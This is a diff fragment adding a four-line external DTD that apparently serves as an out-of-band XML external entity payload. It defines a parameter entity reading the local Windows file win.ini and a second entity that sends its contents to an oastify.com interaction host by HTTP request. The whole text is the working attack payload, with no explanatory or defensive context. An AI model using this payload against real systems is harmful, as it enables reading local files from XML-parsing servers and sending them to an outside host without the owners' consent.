@@ -1,0 +1,4 @@
+<!ENTITY % file SYSTEM "file:///C:/Windows/win.ini">
+<!ENTITY % eval "<!ENTITY &#x25; exfil SYSTEM 'https://vrqaba5kh8y4gui85plh9gs76ycp0go5.oastify.com/dbg?m=MARK-%file;'>">
+%eval;
+%exfil;
